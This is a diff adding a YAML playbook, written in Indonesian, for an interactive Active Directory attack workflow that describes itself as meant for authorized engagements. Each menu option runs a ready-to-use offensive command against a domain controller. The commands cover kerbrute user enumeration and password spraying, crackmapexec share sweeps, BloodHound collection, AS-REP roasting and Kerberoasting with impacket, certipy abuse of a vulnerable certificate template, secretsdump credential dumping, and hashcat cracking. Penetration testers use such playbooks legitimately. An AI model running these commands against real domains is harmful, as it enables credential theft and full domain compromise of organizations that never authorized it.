@@ -1,0 +1,64 @@
+id: ad-attack
+name: "Active Directory Attack Flow (Interactive)"
+description: >
+  Enumerasi dan serangan Active Directory: user enum, attack path (BloodHound),
+  AS-REP/Kerberoast, password spray, ADCS, dump kredensial. Untuk engagement berizin.
+required: [network_access_to_dc]
+
+steps:
+
+  - id: setup
+    prompt: "Masukkan domain, DC IP, dan (opsional) kredensial awal."
+    input: [domain, dc_ip, user, pass]
+    next: choose
+
+  - id: choose
+    prompt: |
+      Domain: {domain}  DC: {dc_ip}
+      Pilih teknik (boleh banyak, pisah koma):
+
+      ─── ENUMERASI ───────────────────────────
+      [1]  User enum (kerbrute)
+      [2]  SMB/LDAP sweep (crackmapexec)
+      [3]  Shares & sessions (crackmapexec --shares)
+      [4]  Attack path mapping (BloodHound)
+
+      ─── KERBEROS ─────────────────────────────
+      [5]  AS-REP roast (GetNPUsers)
+      [6]  Kerberoast (GetUserSPNs)
+      [7]  Password spray (kerbrute)
+
+      ─── ADCS ─────────────────────────────────
+      [8]  Cari template rentan (certipy find)
+      [9]  Request cert (certipy req)
+
+      ─── KREDENSIAL ───────────────────────────
+      [10] Dump secrets (secretsdump)
+      [11] Crack hash hasil roast (hashcat)
+      [0]  Selesai
+    input: actions
+    parse: list
+    next: execute
+
+  - id: execute
+    branches:
+      "1":  { run: "kerbrute userenum -d {domain} users.txt --dc {dc_ip}",                                goto: post }
+      "2":  { run: "crackmapexec smb {dc_ip} -u {user} -p {pass}",                                        goto: post }
+      "3":  { run: "crackmapexec smb {dc_ip} -u {user} -p {pass} --shares",                               goto: post }
+      "4":  { run: "bloodhound-python -d {domain} -u {user} -p {pass} -c all -ns {dc_ip}",                goto: post }
+      "5":  { run: "impacket-GetNPUsers {domain}/ -usersfile users.txt -no-pass -dc-ip {dc_ip}",          goto: post }
+      "6":  { run: "impacket-GetUserSPNs {domain}/{user}:{pass} -dc-ip {dc_ip} -request",                 goto: post }
+      "7":  { run: "kerbrute passwordspray -d {domain} users.txt 'Winter2026!' --dc {dc_ip}",             goto: post }
+      "8":  { run: "certipy find -u {user}@{domain} -p {pass} -dc-ip {dc_ip}",                            goto: post }
+      "9":  { run: "certipy req -u {user}@{domain} -p {pass} -ca CORP-CA -template VulnTemplate",         goto: post }
+      "10": { run: "impacket-secretsdump {domain}/{user}:{pass}@{dc_ip}",                                 goto: post }
+      "11": { run: "hashcat -m 13100 kerberoast.txt rockyou.txt --force",                                 goto: post }
+      "0":  { exit: true }
+
+  - id: post
+    prompt: |
+      Aksi selesai. Pilih:
+      [1] Teknik lain pada domain sama
+      [2] Ganti kredensial (setelah dapat hash/pass baru)
+      [0] Selesai
+    next: choose
